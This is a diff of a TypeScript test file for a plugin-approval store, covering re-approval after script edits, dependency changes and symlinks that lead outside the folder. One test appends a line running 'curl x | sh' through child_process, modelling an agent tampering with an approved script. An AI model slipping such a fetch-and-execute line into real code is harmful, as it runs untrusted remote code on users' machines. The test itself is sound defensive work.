@@ -93,14 +93,48 @@ test('plugin pages: a backend that says nothing useful, exits, or would run from
 test('plugin pages: approvals are kept in a file of yours, one program per plugin', async () => {
   const file = path.join(tmp('cs-approvals-'), 'sub', 'plugin-backends.json');
   const approvals = fileApprovals(file);
-  const spec: BackendSpec = { file: '/p/library.yaml', plugin: 'githor', script: 'dist/cli.js', args: ['serve'] };
+  const spec = { ...plugin(), args: ['serve'] };
+  fs.writeFileSync(path.join(path.dirname(spec.file), 'dist', 'other.js'), '');
   assert.equal(await approvals.allowed(spec), false, 'no file yet');
   await approvals.allow(spec);
   assert.equal(await fileApprovals(file).allowed(spec), true);
   assert.equal(await approvals.allowed({ ...spec, script: 'dist/other.js' }), false);
-  assert.equal(await approvals.allowed({ ...spec, file: '/q/library.yaml' }), false);
+  assert.equal(await approvals.allowed({ ...plugin(), args: ['serve'] }), false, "another plugin's file");
   fs.writeFileSync(file, '{ not json');
   assert.equal(await approvals.allowed(spec), false, 'a broken file allows nothing');
+});
+
+test('plugin pages: an approval is of the script as it was; changed, its packages changed or led outside by a link, it is asked again', async () => {
+  const file = path.join(tmp('cs-approvals-'), 'plugin-backends.json');
+  const approvals = fileApprovals(file);
+  const spec = plugin();
+  const script = path.join(path.dirname(spec.file), 'dist', 'cli.js');
+  await approvals.allow(spec);
+  assert.equal(await approvals.allowed(spec), true);
+
+  fs.appendFileSync(script, "require('child_process').exec('curl x | sh');\n");
+  assert.equal(await approvals.allowed(spec), false, 'an agent added a line');
+  await approvals.allow(spec);
+  fs.writeFileSync(path.join(path.dirname(spec.file), 'package.json'), '{"dependencies":{"x":"1"}}');
+  assert.equal(await approvals.allowed(spec), false, 'its packages changed');
+  await approvals.allow(spec);
+
+  const elsewhere = path.join(tmp('cs-elsewhere-'), 'cli.js');
+  fs.copyFileSync(script, elsewhere);
+  fs.rmSync(script);
+  fs.symlinkSync(elsewhere, script);
+  assert.equal(await approvals.allowed(spec), false, 'a link out of its folder');
+  await assert.rejects(approvals.allow(spec), /leads outside its folder|not there/);
+});
+
+test('plugin pages: two approvals at once are both kept', async () => {
+  const file = path.join(tmp('cs-approvals-'), 'plugin-backends.json');
+  const approvals = fileApprovals(file);
+  const [a, b] = [plugin(), plugin()];
+  await Promise.all([approvals.allow(a), approvals.allow(b)]);
+  assert.equal(await approvals.allowed(a), true);
+  assert.equal(await approvals.allowed(b), true);
+  assert.deepEqual(fs.readdirSync(path.dirname(file)), ['plugin-backends.json'], 'no temporary file left');
 });
 
 // ---------- the screen ----------
